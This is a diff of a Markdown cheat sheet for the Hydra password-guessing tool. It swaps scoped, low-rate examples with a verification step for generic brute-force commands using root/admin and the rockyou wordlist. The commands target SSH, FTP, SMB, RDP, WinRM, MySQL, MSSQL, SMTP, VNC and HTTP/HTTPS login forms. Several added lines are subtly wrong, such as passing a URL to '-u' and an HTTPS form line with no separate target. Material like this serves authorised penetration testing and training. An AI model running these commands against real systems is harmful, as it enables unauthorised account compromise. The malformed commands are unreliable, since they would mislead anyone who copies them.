@@ -37,75 +37,65 @@ Hydra submits username and password candidates to network authentication service
 
 <details open>
 
-<summary>Modules and Inputs</summary>
+<summary>Core Flags</summary>
 
-{% code title="Inspect SSH module usage" overflow="wrap" %}
-```bash
-hydra -U ssh
+{% code title="Single username" overflow="wrap" %}
+```text
+-l admin
 ```
 {% endcode %}
 
-{% code title="Check one credential pair" overflow="wrap" %}
-```bash
-hydra -l analyst -p 'REPLACE_PASSWORD' -t 1 ssh://192.0.2.20
+{% code title="Username wordlist" overflow="wrap" %}
+```text
+-L usernames.txt
 ```
 {% endcode %}
 
-{% code title="Test a password list for one account" overflow="wrap" %}
-```bash
-hydra -l analyst -P candidates.txt -t 2 ssh://192.0.2.20
+{% code title="Single password" overflow="wrap" %}
+```text
+-p password123
 ```
 {% endcode %}
 
-Each input line uses username:password; pairs are not expanded into a Cartesian product.
-
-{% code title="Read pre-paired credentials" overflow="wrap" %}
-```bash
-hydra -C pairs.txt -t 2 ftp://192.0.2.21
+{% code title="Password wordlist" overflow="wrap" %}
+```text
+-P /usr/share/wordlists/rockyou.txt
 ```
 {% endcode %}
 
-{% code title="Use a nondefault SSH port" overflow="wrap" %}
-```bash
-hydra -l analyst -P candidates.txt -s 2222 -t 2 192.0.2.20 ssh
+{% code title="Colon-separated credentials file (user:pass format)" overflow="wrap" %}
+```text
+-C creds.txt
 ```
 {% endcode %}
 
-</details>
-
-<details open>
-
-<summary>Web Authentication</summary>
-
-{% code title="Inspect form module options" overflow="wrap" %}
-```bash
-hydra -U http-post-form
+{% code title="Number of parallel connections (default: 16)" overflow="wrap" %}
+```text
+-t 16
 ```
 {% endcode %}
 
-{% code title="Match a form failure string" overflow="wrap" %}
-```bash
-hydra -l analyst -P candidates.txt -t 2 app.example.test http-post-form '/login:user=^USER^&password=^PASS^:F=Invalid credentials'
+{% code title="Stop after first valid login found" overflow="wrap" %}
+```text
+-f
 ```
 {% endcode %}
 
-Verify the marker does not appear in failed or redirected responses.
-
-{% code title="Use an explicit success marker" overflow="wrap" %}
-```bash
-hydra -l analyst -P candidates.txt -t 2 app.example.test https-post-form '/login:user=^USER^&password=^PASS^:S=Welcome analyst'
+{% code title="Verbose output" overflow="wrap" %}
+```text
+-v
 ```
 {% endcode %}
 
-{% code title="Check HTTP Basic authentication" overflow="wrap" %}
-```bash
-hydra -l analyst -P candidates.txt -t 2 app.example.test https-get /restricted/
+{% code title="Show each attempt (very verbose)" overflow="wrap" %}
+```text
+-V
 ```
 {% endcode %}
 
-{% code title="Check an FTP service" overflow="wrap" %}
-```bash
-hydra -l analyst -P candidates.txt -t 2 ftp://192.0.2.21
+{% code title="Custom port" overflow="wrap" %}
+```text
+-s 2222
 ```
 {% endcode %}
 
@@ -113,37 +103,113 @@ hydra -l analyst -P candidates.txt -t 2 ftp://192.0.2.21
 
 <details open>
 
-<summary>Run Control</summary>
+<summary>Network Protocols</summary>
 
-{% code title="Stop after a match on the host" overflow="wrap" %}
-```bash
-hydra -l analyst -P candidates.txt -t 2 -f ssh://192.0.2.20
+{% code title="SSH brute force" overflow="wrap" %}
+```text
+hydra -l root -P wordlist.txt ssh://10.10.10.10
 ```
 {% endcode %}
 
-{% code title="Set response timeout" overflow="wrap" %}
-```bash
-hydra -l analyst -P candidates.txt -t 1 -w 10 ssh://192.0.2.20
+{% code title="FTP brute force" overflow="wrap" %}
+```text
+hydra -l admin -P wordlist.txt ftp://10.10.10.10
 ```
 {% endcode %}
 
-{% code title="Write the result file" overflow="wrap" %}
-```bash
-hydra -l analyst -P candidates.txt -t 2 -o evidence/hydra.txt ssh://192.0.2.20
+{% code title="SMB brute force (Windows shares)" overflow="wrap" %}
+```text
+hydra -l admin -P wordlist.txt smb://10.10.10.10
 ```
 {% endcode %}
 
-{% code title="Resume a restore file" overflow="wrap" %}
-```bash
-hydra -R
+{% code title="RDP brute force" overflow="wrap" %}
+```text
+hydra -l administrator -P wordlist.txt rdp://10.10.10.10
 ```
 {% endcode %}
 
-Interactive verification distinguishes a true login from module-specific response ambiguity.
+{% code title="WinRM brute force" overflow="wrap" %}
+```text
+hydra -l admin -P wordlist.txt 10.10.10.10 winrm
+```
+{% endcode %}
 
-{% code title="Verify a reported SSH match separately" overflow="wrap" %}
-```bash
-ssh -p 2222 analyst@192.0.2.20
+{% code title="MySQL brute force" overflow="wrap" %}
+```text
+hydra -l admin -P wordlist.txt 10.10.10.10 mysql
+```
+{% endcode %}
+
+{% code title="MSSQL brute force" overflow="wrap" %}
+```text
+hydra -l admin -P wordlist.txt 10.10.10.10 mssql
+```
+{% endcode %}
+
+{% code title="SMTP email authentication brute force" overflow="wrap" %}
+```text
+hydra -l admin -P wordlist.txt smtp://10.10.10.10
+```
+{% endcode %}
+
+{% code title="VNC brute force" overflow="wrap" %}
+```text
+hydra -l root -P wordlist.txt 10.10.10.10 vnc
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>HTTP Form Attacks</summary>
+
+{% code title="HTTP POST form — failure string detection" overflow="wrap" %}
+```text
+hydra -l admin -P wordlist.txt 10.10.10.10 http-post-form "/login:username=^USER^&password=^PASS^:F=Invalid credentials"
+```
+{% endcode %}
+
+{% code title="HTTP POST form — success string detection" overflow="wrap" %}
+```text
+hydra -l admin -P wordlist.txt 10.10.10.10 http-post-form "/login:username=^USER^&password=^PASS^:S=Welcome"
+```
+{% endcode %}
+
+{% code title="HTTP GET form brute force" overflow="wrap" %}
+```text
+hydra -l admin -P wordlist.txt 10.10.10.10 http-get-form "/login:user=^USER^&pass=^PASS^:F=error"
+```
+{% endcode %}
+
+{% code title="HTTP POST form with session cookie" overflow="wrap" %}
+```text
+hydra -l admin -P wordlist.txt 10.10.10.10 http-post-form "/login:user=^USER^&pass=^PASS^:F=Invalid:H=Cookie\: PHPSESSID=abc123"
+```
+{% endcode %}
+
+{% code title="HTTP form on non-standard port" overflow="wrap" %}
+```text
+hydra -l admin -P wordlist.txt -s 8080 10.10.10.10 http-post-form "/login:user=^USER^&pass=^PASS^:F=error"
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>HTTPS &amp; Proxy</summary>
+
+{% code title="HTTPS POST form" overflow="wrap" %}
+```text
+hydra -l admin -P wordlist.txt https-post-form "target.com/login:user=^USER^&pass=^PASS^:F=error"
+```
+{% endcode %}
+
+{% code title="HTTPS with full URL" overflow="wrap" %}
+```text
+hydra -l admin -P wordlist.txt -u https://target.com http-post-form "/login:user=^USER^&pass=^PASS^:F=error"
 ```
 {% endcode %}
 
